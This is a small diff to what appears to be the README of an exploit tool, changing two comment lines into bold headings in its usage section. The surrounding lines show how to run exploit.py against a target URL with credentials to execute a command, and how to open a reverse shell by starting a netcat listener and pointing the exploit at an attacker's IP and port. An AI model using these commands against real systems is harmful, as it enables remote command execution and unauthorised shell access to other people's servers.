@@ -37,10 +37,10 @@ pip install requests
 Single Command
 python3 exploit.py --url https://target.com -e user@example.com -p pass --cmd 'id'
 Reverse Shell
-# Terminal 1
+**Terminal 1**
 nc -lvnp 4444
 
-# Terminal 2
+**Terminal 2**
 python3 exploit.py --url https://target.com -e user@example.com -p pass \
     --reverse-shell --lhost YOUR_IP --lport 4444
 Interactive Shell
